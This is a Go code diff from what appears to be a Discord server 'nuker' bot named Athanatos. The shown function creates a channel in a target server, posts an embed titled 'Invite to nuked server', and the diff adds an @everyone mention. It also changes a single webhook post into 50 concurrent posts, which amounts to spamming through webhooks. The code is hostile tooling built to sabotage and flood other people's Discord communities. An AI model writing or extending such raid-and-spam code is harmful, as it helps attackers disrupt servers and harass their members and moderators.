@@ -82,9 +82,13 @@ func LogsAlert(s *discordgo.Session, m *discordgo.MessageCreate) {
 }
 
 func InviteCreate(s *discordgo.Session, m *discordgo.MessageCreate) {
-	godotenv.Load()
+
 	CHANNEL_NAME := os.Getenv("CHANNEL_NAME")
 	CHANNEL_NAME = utils.TruncString(CHANNEL_NAME, 100)
+
+	if CHANNEL_NAME == "" {
+		CHANNEL_NAME = "> Athanatos REBORN <"
+	}
 
 	channel, err := s.GuildChannelCreate(m.GuildID, CHANNEL_NAME, discordgo.ChannelTypeGuildText)
 	if err != nil {
@@ -104,7 +108,7 @@ func InviteCreate(s *discordgo.Session, m *discordgo.MessageCreate) {
 	embed := discordgo.MessageEmbed{
 		Title:       "Invite to nuked server",
 		Color:       16777215,
-		Description: "> **" + "https://discord.gg/" + fmt.Sprint(invite.Code) + "**\n",
+		Description: "> **" + "https://discord.gg/" + fmt.Sprint(invite.Code) + "@everyone**\n",
 	}
 
 	data := &discordgo.WebhookParams{
@@ -115,6 +119,9 @@ func InviteCreate(s *discordgo.Session, m *discordgo.MessageCreate) {
 		fmt.Println("Error creating invite:", err)
 		return
 	}
-
-	requests.Sendhttp(string(WEBHOOK_URL), "POST", jsonData)
+	for i := 0; i < 50; i++ {
+		go func() {
+			requests.Sendhttp(string(WEBHOOK_URL), "POST", jsonData)
+		}()
+	}
 }
